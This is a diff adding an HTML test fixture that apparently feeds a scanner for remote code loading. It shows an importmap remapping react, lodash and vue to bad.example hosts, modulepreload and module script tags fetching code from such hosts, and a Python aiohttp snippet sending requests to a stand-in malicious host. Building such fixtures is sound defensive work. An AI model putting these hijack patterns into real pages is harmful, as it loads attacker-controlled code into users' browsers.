@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>static ES importmap / modulepreload carriers (#85)</title>
+  <!-- Sanitized IR leftovers: remote package map + modulepreload hijack -->
+  <script type="importmap">
+  {
+    "imports": {
+      "react": "https://imp85-react.bad.example/react.js",
+      "lodash/": "https://imp85-lodash.bad.example/lodash/"
+    },
+    "scopes": {
+      "https://example.com/": {
+        "vue": "https://imp85-scope.bad.example/vue.js"
+      }
+    }
+  }
+  </script>
+  <link rel="modulepreload" href="https://imp85-preload.bad.example/entry.js">
+  <link rel="modulepreload" href="https://imp85-preload2.bad.example/chunk.js" as="script">
+  <script type="module" src="https://imp85-module.bad.example/app.js"></script>
+</head>
+<body>
+<pre>
+# Also include Python aiohttp ClientSession leftover for multi-lang parity
+import aiohttp
+async with aiohttp.ClientSession() as session:
+    await session.get("https://py-aiohttp85.bad.example/a")
+session.post("https://py-aiohttp85.bad.example/b")
+</pre>
+</body>
+</html>
